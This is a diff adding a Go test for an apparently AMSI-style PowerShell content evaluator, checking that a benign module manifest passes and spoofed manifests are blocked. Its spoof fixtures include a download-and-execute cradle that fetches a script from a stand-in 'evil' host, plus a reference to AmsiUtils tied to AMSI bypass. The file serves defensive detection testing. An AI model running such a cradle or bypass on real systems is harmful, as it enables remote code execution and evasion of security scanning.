@@ -73,6 +73,35 @@ func TestContentEvaluatorNormalisesObfuscation(t *testing.T) {
 	}
 }
 
+func TestContentEvaluatorAllowsBenignPSD1ManifestAndRejectsSpoof(t *testing.T) {
+	manifest := "@{\r\nGUID=\"1DA87E53-152B-403E-98DC-74D7B4D63D59\"\r\nAuthor=\"Microsoft Corporation\"\r\nModuleVersion=\"3.1.0.0\"\r\nCmdletsToExport=\"Invoke-WebRequest\",\"Add-Type\",\"Invoke-Expression\"\r\nCompatiblePSEditions = @('Desktop')\r\n}"
+	encoded := make([]byte, 0, len(manifest)*2)
+	for _, ch := range manifest {
+		encoded = append(encoded, byte(ch), byte(ch>>8))
+	}
+	eval := NewContentEvaluator()
+	dec, err := eval.Evaluate(context.Background(), amsi.Request{
+		ContentName: `C:\Windows\System32\WindowsPowerShell\v1.0\Modules\Microsoft.PowerShell.Utility\Microsoft.PowerShell.Utility.psd1`,
+		Content:     encoded,
+		ContentSize: uint64(len(encoded)),
+	})
+	if err != nil || dec.Block {
+		t.Fatalf("benign UTF-16LE psd1 manifest blocked: err=%v dec=%+v", err, dec)
+	}
+	// Spoofed manifest containing executable syntax must STILL be blocked.
+	spoofs := []string{
+		"@{ GUID=\"1\"; ModuleVersion=\"1\"; CmdletsToExport=@(); x = IEX (New-Object Net.WebClient).DownloadString('http://evil/a.ps1') }",
+		"@{ GUID=\"1\"; ModuleVersion=\"1\"; CmdletsToExport=\"Invoke-Expression\"; AmsiUtils }",
+		"@{ GUID=\"1\"; ModuleVersion=\"1\"; CmdletsToExport=Invoke-Expression, \"Add-Type\", \"Invoke-WebRequest\" }",
+	}
+	for _, s := range spoofs {
+		dec, err := eval.Evaluate(context.Background(), amsi.Request{Content: []byte(s), ContentSize: uint64(len(s))})
+		if err != nil || !dec.Block {
+			t.Fatalf("spoofed manifest was NOT blocked: %q err=%v dec=%+v", s, err, dec)
+		}
+	}
+}
+
 func TestContentEvaluatorAllowsBenignAdministration(t *testing.T) {
 	benign := []string{
 		`Get-ChildItem -Path C:\Windows -Filter *.log | Select-Object -First 10`,
